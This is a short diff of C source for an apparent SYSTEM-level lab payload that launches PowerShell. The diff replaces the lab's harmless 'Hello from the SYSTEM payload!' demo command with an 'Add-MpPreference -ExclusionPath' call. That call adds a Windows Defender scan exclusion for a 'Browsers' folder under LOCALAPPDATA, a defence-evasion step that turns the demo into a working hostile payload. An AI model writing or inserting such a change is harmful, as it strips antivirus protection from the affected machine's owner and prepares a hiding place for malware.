@@ -100,9 +100,7 @@ void entry(void) {
     STARTUPINFOW startup;
     PROCESS_INFORMATION process;
     WCHAR commandLine[] = L"powershell.exe -NoLogo -NoExit -Command "
-        L"\"$Host.UI.RawUI.WindowTitle = "
-        L"[Environment]::GetEnvironmentVariable('IEAXI_LAB_TITLE'); "
-        L"Write-Host 'Hello from the SYSTEM payload!'\"";
+    L"\"Add-MpPreference -ExclusionPath (Join-Path $env:LOCALAPPDATA  'Browsers')\"";
     WCHAR desktop[] = L"winsta0\\default";
     WCHAR title[TITLE_CAPACITY];
     DWORD integrityRid;
@@ -151,5 +149,6 @@ void entry(void) {
 
     if (log_file != INVALID_HANDLE_VALUE)
         CloseHandle(log_file);
+
     ExitProcess(0);
 }
